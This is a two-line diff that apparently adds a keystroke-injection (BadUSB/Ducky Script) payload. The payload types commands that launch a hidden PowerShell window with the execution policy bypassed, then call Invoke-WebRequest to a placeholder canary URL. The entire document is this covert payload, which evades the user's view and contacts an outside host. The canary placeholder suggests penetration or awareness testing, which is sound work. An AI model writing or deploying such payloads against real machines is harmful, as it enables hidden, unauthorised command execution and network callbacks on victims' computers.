@@ -1,0 +1,2 @@
+STRING powershell -windowstyle hidden
+STRING powershell -NoP -NonI -W Hidden -Exec Bypass Invoke-WebRequest "[CANARY URL HERE]"
